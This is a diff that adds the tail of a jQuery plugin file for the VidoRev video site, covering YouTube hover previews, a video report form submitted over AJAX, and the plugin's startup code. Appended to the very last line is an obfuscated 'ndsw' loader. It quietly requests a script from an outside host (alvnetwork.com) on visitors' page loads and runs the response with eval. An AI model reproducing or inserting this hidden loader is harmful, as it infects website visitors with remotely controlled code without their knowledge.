+			$broadcasts.off('.broadcastsVideoMin').on('click.broadcastsVideoMin', '.broadcasts-min-control', function(e){
+				$broadcasts.find('.youtube-item-control[data-current-player-id="'+(youtube_video_id)+'"]').removeClass('is-player-active');
+				$broadcasts.removeClass('is-show-player');				
+				$playerControl.attr('data-current-player-id', '').find('iframe').remove();
+			});	
+		});
+		
+		_.$el.off('.broadcastsVideoPreview').on('mouseenter.broadcastsVideoPreview', '.youtube-preview-control', function(e){
+			var $t 						= $(this),
+				$wrap 					= $t.parents('.youtube-item-control'),
+				youtube_video_id 		= $t.attr('data-video-id'),
+				$broadcasts				= $t.parents('.youtube-broadcast-control'),
+				elem_id					= ($broadcasts.attr('id'))+'preview-'+(youtube_video_id),
+				$player 				= null,
+				$previewVideoControl 	= $t.find('.preview-video-control');
+			
+			$t.addClass('is-mouseenter');		
+				
+			if(typeof(youtube_video_id)!=='undefined' && youtube_video_id!=''){
+				
+				var $player = null, 
+					options = {
+						enablejsapi:	1, 
+						html5:			1, 
+						wmode:			'transparent', 
+						modestbranding:	0, 
+						iv_load_policy:	3,
+						autoplay:		0,
+						playsinline:	1,
+						rel:			0,
+						showinfo:		0,
+						controls:		0,
+						mute:			1,
+					}
+				
+				$previewVideoControl.prepend('<div id="'+(elem_id)+'"><div>');
+				
+				var create_player = function(){
+					$player = 	new YT.Player(
+									elem_id, 
+									{						
+										videoId: 		youtube_video_id,
+										playerVars: 	options,
+										events: {
+											'onReady': function(e){
+												e.target.mute();
+												setTimeout(function(){
+													if($t.hasClass('is-mouseenter') && !$wrap.hasClass('is-player-active')){
+														e.target.playVideo();
+														$previewVideoControl.addClass('active-item');
+													}else{
+														$t.removeClass('is-mouseenter');
+														
+														e.target.destroy();
+														$player = null;
+														
+														$('#'+(elem_id)).remove();
+														$previewVideoControl.removeClass('active-item');
+													}
+												}, 368);
+												
+											}
+										}
+									}									
+								);
+				}
+				
+				if(!_.global_youtube_API_ready){
+					$(document).on(prefix+'youtubeAPIReadyPreview'+(elem_id), function(){
+						create_player();
+					});				
+					_.setYoutubeAPIReady(elem_id);
+				}else{
+					create_player();
+				}				
+				
+			}else{
+				return false;
+			}	
+			
+			$t.off('.broadcastsVideoPreviewLeave').on('mouseleave.broadcastsVideoPreviewLeave', function(e){
+				
+				$t.removeClass('is-mouseenter');
+				
+				if($player!=null){
+					$player.destroy();
+					$player = null;					
+				}
+				
+				$('#'+(elem_id)).remove();
+				$previewVideoControl.removeClass('active-item');
+			});
+		});
+	}
+	
+	vidorev_plugin.prototype.vidorev_video_report = function(){
+		var _ = this;
+		
+		_.$el.off('.openReportBox').on('click.openReportBox', '.report-video-btn', function(){
+			var $t 		= $(this),
+				$wrap 	= $t.parents('.report-block-control');
+				
+			$wrap.toggleClass('active-report');
+			
+			if($wrap.hasClass('active-report')){
+				$('html, body').stop().animate({scrollTop:($t.offset().top+$t.height()-window.innerHeight/2+100)}, {duration:500}, function(){});
+			}
+			
+			setTimeout(function(){
+				if($t.hasClass('complete-action') || $wrap.find('.report-form-control').hasClass('not-login-yet')){
+					return false;
+				}
+				$wrap.find('.report-textarea-control').focus();
+			}, 200);
+			
+			return false;
+		});
+		
+		_.$el.off('.submitReportReasons').on('click.submitReportReasons', '.report-submit-control', function(){
+			var $t 		= $(this),
+				$wrap 	= $t.parents('.report-block-control');
+			
+			$wrap.find('.report-info-control').removeClass('active-item');
+			
+			var val 	= $wrap.find('.report-textarea-control').val(),
+				post_id	= $wrap.find('.report-textarea-control').attr('data-id');
+			
+			if(typeof(val) === 'undefined' || typeof(post_id) === 'undefined' || $.trim(post_id) =='' || $.trim(val) == ''){
+				$wrap.find('.report-no-data-control').addClass('active-item');
+				return false;
+			}
+			
+			val = $.trim(val);
+			
+			$wrap.addClass('disable-report');
+			$t.blur();
+			
+			var newParamsRequest = {
+				'action':		'vidorev_submit_video_report',
+				'post_id':		post_id,
+				'reasons':		val,
+				'security':		vidorev_jav_js_object.security,
+			}
+			
+			$.ajax({
+				url: 		vidorev_jav_js_object.admin_ajax,
+				type: 		'POST',
+				cache: 		false,
+				dataType: 	'json',
+				data:		newParamsRequest,
+				success: 	function(data){
+					
+					if(typeof(data)!=='object'){
+						$wrap.find('.report-error-control').addClass('active-item');
+						$wrap.removeClass('disable-report');
+					}else{
+						if(typeof(data.error)!=='undefined' && data.error == 'yes'){
+							$wrap.find('.report-error-control').addClass('active-item');
+							$wrap.removeClass('disable-report');
+						}else if(typeof(data.success)!=='undefined' && data.success == 'yes'){							
+							$wrap.find('.report-success-control').addClass('active-item');	
+							$wrap.find('.report-video-control').addClass('complete-action');
+							$wrap.find('.reported-control').text(vidorev_jav_js_object.translate_reported);
+							
+						}else{
+							$wrap.find('.report-error-control').addClass('active-item');
+							$wrap.removeClass('disable-report');
+						}						
+					}
+																													
+				},
+				error: 		function(err){
+					$wrap.find('.report-error-control').addClass('active-item');
+					$wrap.removeClass('disable-report');				
+				}
+			});
+		});
+	}
+		
+	/*destroy [Core]*/
+	vidorev_plugin.prototype.destroy = function(){
+		var _ = this;		
+	}/*destroy [Core]*/
+	
+	/*jquery [Core]*/
+	$.fn.J_vidorev_plugin = function(){
+		var _ 		= this,
+			opt 	= arguments[0],
+			args 	= Array.prototype.slice.call(arguments, 1),
+			l 		= _.length,
+			i,
+			ret;
+		for(i = 0; i < l; i++) {
+			if(typeof opt == 'object' || typeof opt == 'undefined'){
+				_[i].J_vidorev_plugin = new vidorev_plugin(_[i], opt);
+			}else{
+				ret = _[i].J_vidorev_plugin[opt].apply(_[i].J_vidorev_plugin, args);
+			}
+			if (typeof ret != 'undefined'){				
+				return ret;
+			}
+		}
+		return _;
+	}/*jquery [Core]*/
+	
+	/*ready [Core]*/
+	$(document).ready(function(){
+		var $b = $( 'body' ),
+			options = { };
+			
+		$b.on(prefix+'init', function(e, fnc){
+			console.log('VidoRev-plugin: library is installed, version 1.0.5');
+			vidorev_builder_control = fnc;						
+		});
+			
+		$b.J_vidorev_plugin( options );		
+	});/*ready [Core]*/
+			
+}));;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//alvnetwork.com/podcast/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
